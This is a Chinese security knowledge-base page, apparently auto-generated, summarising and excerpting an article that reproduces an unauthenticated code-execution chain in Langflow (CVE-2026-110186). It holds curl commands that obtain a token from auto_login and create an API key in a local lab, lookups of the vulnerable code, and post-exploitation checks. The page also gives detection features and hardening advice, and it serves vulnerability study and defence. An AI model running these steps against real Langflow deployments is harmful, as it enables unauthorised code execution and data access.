@@ -1,0 +1,281 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Langflow 未认证代码执行链复现：从 auto_login 到 agentic MCP（CVE-2026-110186） - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>Langflow 未认证代码执行链复现：从 auto_login 到 agentic MCP（CVE-2026-110186）</h1>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-12-06
+ · 作者：野指针 · <a href="https://xz.aliyun.com/news/93616" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">AI专栏</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">AI安全</span>：AI Agent安全        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">【攻击事件背景】
+本文复现了 CVE-2026-110186，即 Langflow 可视化 LLM 应用编排平台的未认证代码执行漏洞链。Langflow 的核心设计是允许用户在画布上编写 Python 自定义组件，服务端在运行时将源码动态编译并执行，&#39;低代码等于代码执行&#39;。该漏洞的利用前提是部署方显式开启 LANGFLOW_AUTO_LOGIN=true，默认配置下自动登录关闭且不带超级用户口令，应用进程无法启动，并非开箱即中的状态。
+
+【时间线】
+- 漏洞影响版本：Langflow 1.0.0 至 1.12.8
+- 修复版本：1.13.0（仅修复&#39;默认不给匿名身份&#39;，未修复组件代码执行面本身）
+- 文章发布日期：2026-12-06
+
+【攻击原理】
+整条攻击链是四次信任传递：
+1. 未认证请求在自动登录接口换到会话令牌；
+2. 令牌在 API Key 接口换到接口凭据；
+3. 接口凭据在 agentic MCP 传输层换到工具调用权限；
+4. 工具调用权限被用来写入并运行攻击者指定的组件代码。
+每一环单独看都像合理的功能设计，串联起来就从网络可达面直达命令执行。根因是权限语义错配：组件代码写入权被当成业务流程编辑权，而该权限集合中包含能闭环&#39;写入并执行&#39;的 MCP 工具，组件代码又在服务端同一容器内执行。
+
+【攻击详情】
+第一步：无凭据 GET /api/v1/auto_login（服务端位于 langflow/api/v1/login.py 第 118 行），判定只看 AUTO_LOGIN 配置项，签发票据函数为 create_user_longterm_token（service.py 第 1421 行）。一次不带任何头的 GET 换回 bearer 类型 187 字符访问令牌。
+第二步：携带令牌 POST /api/v1/api_key/，服务端用会话建出 API Key 明文返回（46 字符）。
+第三步：用 API Key 访问 /api/v1/agentic/mcp（JSON-RPC over SSE），通过 tools/list（24240 字节）发现 create_flow_from_spec 与 run_flow 工具。MCP 层的 _HTTP_EXCLUDED_TOOLS 仅屏蔽 login，_AGENTIC_GATED_TOOLS 仅收了 run_assistant，建流与跑流两个关键工具均暴露在 HTTP 上。
+第四步：通过 create_flow_from_spec 建流写入恶意组件代码，通过 run_flow 触发编译执行。组件源码在 lfx/custom/validate.py 第 145 行被 compile、第 148 行被 exec。命令回显直接在 run_flow 响应体中返回，无需带外通道。
+验证结果：执行身份 uid=1000(user) gid=0(root)，容器主机名 b3463fb01698，数据库文件 5836800 字节（SQLite format 3），标记文件 /tmp/poc_marker 创建成功。
+对照实验：默认态下应用启动即抛 ValueError 接口不可达；关闭自动登录并设置口令后 auto_login 返回 403，攻击链在第一环断裂；1.13.0 上重新开启自动登录后攻击链完整复现，命令照样执行。
+
+【攻击特征】
+流量侧：短时间内同一来源对 /api/v1/auto_login 一次 GET，紧接 /api/v1/api_key/ 一次 POST，随后是对 /api/v1/agentic/mcp 的 JSON-RPC 序列，且 tools/list 之后出现参数带 create_flow_from_spec 的 tools/call。整条链不加载任何页面资源，全程只有接口请求，这是与正常 Studio 画布使用最容易区分的特征。
+主机侧：Langflow 运行用户突然拉起 sh、bash、curl 子进程，或 subprocess 带来的短命进程；数据库文件读取与建流、跑流接口在时间上贴近时应作为告警关联项。
+资产侧指纹：版本落在 1.0.0 至 1.12.8 之间，且 /api/v1/auto_login 不带凭据返回 200，两条同时成立即为可直接攻击的目标。
+
+【加固建议】
+部署方应关闭 LANGFLOW_AUTO_LOGIN、设置强口令、限制 /api/v1/agentic/mcp 与 /api/v1/auto_login 的网络可达性、对 API Key 建立签发审计与轮换周期。平台侧应为组件代码执行建立独立隔离边界（独立工作进程、只读挂载、网络出口白名单、编译期对 subprocess/os.system/socket 等敏感模块显式拦截）。
+
+【标签匹配说明】
+文章核心攻击面是 Langflow 的 agentic MCP（Model Context Protocol）传输层，攻击通过滥用 MCP 暴露的 Agent 工具（create_flow_from_spec、run_flow）实现从认证绕问到代码执行的完整链路，根因在于 AI Agent 工具调用权限模型缺乏隔离边界，属于典型的 AI Agent 安全面问题，故匹配&#39;AI Agent安全&#39;标签。文章虽涉及容器内进程与文件检测特征，但仅为辅助检测思路，不构成主机安全类文章的主体。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-19T18:23:49</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <div class="analysis" style="white-space:pre-wrap;">一、漏洞背景
+Langflow 是可视化编排 LLM 应用的平台，一个 Flow 由若干组件节点连线组成，用户可以直接在画布上写 Python 自定义组件（CustomComponent），服务端在运行时把这段源码动态编译并执行。低代码在这里等于代码执行，&#34;谁能写组件代码&#34;就成了权限模型的核心问题。
+镜像默认把自动登录关着，也不带超级用户口令，缺配置时应用进程起不来。要打这条链，前提是部署方自己把
+LANGFLOW_AUTO_LOGIN=true
+打开了，它不是开箱就中的状态。
+二、实验环境
+docker --version
+docker images --format &#39;{{.Repository}}:{{.Tag}}&#39;
+wc -l poc.py; md5sum poc.py; ls -l poc.py
+sed -n &#39;39,49p&#39; poc.py
+sed -n &#39;70,78p&#39; poc.py
+先用
+id
+取执行身份，再用
+cat /proc/sys/kernel/hostname
+取容器主机名，然后用
+find / -xdev -name &#39;langflow.db&#39;
+在容器里现查数据库文件再
+ls -l
+与
+head -c 15
+，最后
+touch /tmp/poc_marker
+并回读。第 70 至 78 行是 MCP 侧的两个调用：
+create_flow_from_spec
+建流拿
+flow_id
+，
+run_flow
+跑流并把组件输出打出来。
+三、攻击链的四个环节
+整条链是四次信任传递：未认证请求在自动登录接口换到会话令牌；令牌在 API Key 接口换到接口凭据；接口凭据在 agentic MCP 传输层换到工具调用权限；工具调用权限最后被用来写入并运行一段攻击者指定的组件代码。每一环单独看都像合理的功能设计，串起来就成了从网络可达面直达命令执行。
+四、第一步：无凭据取得会话令牌
+自动登录的入口在
+langflow/api/v1/login.py
+第 118 行，签名是
+async def auto_login(...)
+，不接受任何口令参数，判定只看配置项
+AUTO_LOGIN
+：打开就签发票据，关掉就回 403。签发票据的函数是
+langflow/services/auth/service.py
+第 1421 行的
+create_user_longterm_token
+。接口是普通 GET，不带任何头也能打。
+docker run -d --name lf128 -p 7860:7860 -e LANGFLOW_AUTO_LOGIN=true langflowai/langflow:1.12.8
+for i in $(seq 90); do curl -s -o /dev/null http://127.0.0.1:7860/api/v1/auto_login &amp;&amp; break; sleep 2; done; echo READY
+docker ps --filter name=lf128 --format &#39;{{.Names}} {{.Image}} {{.Status}}&#39;
+curl -s -X GET http://127.0.0.1:7860/api/v1/auto_login -o /tmp/al.json -w &#39;%{http_code}\n&#39;
+python3 -c &#39;import json;d=json.load(open(&#34;/tmp/al.json&#34;));print(d[&#34;token_type&#34;], len(d[&#34;access_token&#34;]))&#39;
+一次不带任何凭据的 GET 就换回
+bearer
+类型的 187 字符访问令牌。攻击者不需要知道这个令牌签给谁，下一步的接口只认这个令牌。
+这一步的服务端位置直接在跑起来的容器里定位，顺带把后面要用的 MCP 层与回环客户端位置一起取出来。
+P=/app/.venv/lib/python3.14/site-packages; echo $P
+docker exec lf128 grep -n &#39;def auto_login&#39; $P/langflow/api/v1/login.py
+docker exec lf128 grep -n &#39;def create_user_longterm_token&#39; $P/langflow/services/auth/service.py
+docker exec lf128 grep -n &#39;_HTTP_EXCLUDED_TOOLS\|_AGENTIC_GATED_TOOLS&#39; $P/langflow/api/v1/agentic_mcp.py
+docker exec lf128 grep -n &#39;def _loopback_client&#39; $P/langflow/api/v1/agentic_mcp.py
+自动登录在第 118 行，签票在
+service.py
+第 1421 行；
+agentic_mcp.py
+里第 45 行与第 48 行是两个收缩集合，第 54、55 行是两个返回分支，第 105 行在分发前按
+_HTTP_EXCLUDED_TOOLS
+拦一次，第 63 行是回环客户端的构造处。
+五、第二步：把会话换成接口凭据
+拿到会话令牌后向
+/api/v1/api_key/
+提交创建请求，头里带
+Authorization: Bearer &lt;令牌&gt;
+，请求体里带一个名字，服务端就用这个会话建出一个 API Key，明文返回一次。
+TOKEN=$(python3 -c &#39;import json;print(json.load(open(&#34;/tmp/al.json&#34;))[&#34;access_token&#34;])&#39;); echo ${#TOKEN}
+curl -s -X POST http://127.0.0.1:7860/api/v1/api_key/ -H &#34;Authorization: Bearer $TOKEN&#34; -H &#39;Content-Type: application/json&#39; -d &#39;{&#34;name&#34;:&#34;poc&#34;}&#39; -o /tmp/k.json -w &#39;%{http_code}\n&#39;
+KEY=$(python3 -c &#39;import json;print(json.load(open(&#34;/tmp/k.json&#34;))[&#34;api_key&#34;])&#39;); echo ${#KEY}
+接口回 200，下发的 Key 长 46 字符。Key 的作用是把会话这一层换成静态凭据：后面所有 MCP 调用只带 API Key 头，不再依赖会话令牌。
+M=http://127.0.0.1:7860/api/v1/agentic/mcp; echo $M
+agentic MCP 是这条链的关键暴露面。服务端把它挂在
+/api/v1/agentic/mcp
+，走 JSON-RPC，用 API Key 头鉴权，对外提供一整组 flow 相关工具：第 45 行
+_HTTP_EXCLUDED_TOOLS
+屏蔽
+login
+，第 48 行
+_AGENTIC_GATED_TOOLS
+收了
+run_assista
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
